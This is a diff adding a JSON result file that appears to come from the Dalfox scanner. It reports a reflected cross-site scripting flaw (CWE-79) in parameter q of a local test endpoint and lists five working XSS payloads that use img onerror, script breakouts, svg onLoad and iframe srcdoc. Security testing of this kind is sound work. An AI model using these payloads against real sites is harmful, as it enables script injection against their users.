@@ -1,0 +1,28 @@
+[
+  {
+    "injection_point": "http://localhost:8888/xss/reflect?q=",
+    "base_url": "http://localhost:8888/xss/reflect",
+    "path": "/xss/reflect",
+    "parameter": "q",
+    "best_payload": "\"><img/src/onerror=.1|alert`` class=dalfox>",
+    "severity": "High",
+    "type": "V",
+    "confidence": 0,
+    "source": "Dalfox",
+    "evidence": "1 line:  >搜索结果：test\"><img/src/onerror=.1|alert`` class=dalfox></h2><form method",
+    "cwe": "CWE-79",
+    "method": "GET",
+    "total_payloads": 15,
+    "sources": [
+      "Dalfox"
+    ],
+    "score": 190,
+    "all_payloads": [
+      "\"><img/src/onerror=.1|alert`` class=dalfox>",
+      "</ScriPt><sCripT class=dalfox>alert(1)</sCriPt>",
+      "'><svg/class='dalfox'onLoad=alert(1)>",
+      "</script><svg><script/class=dalfox>alert(1)</script>-%26apos;",
+      "'\"><iframe srcdoc=\"<input onauxclick=alert(1)>\" class=dalfox></iframe>"
+    ]
+  }
+]
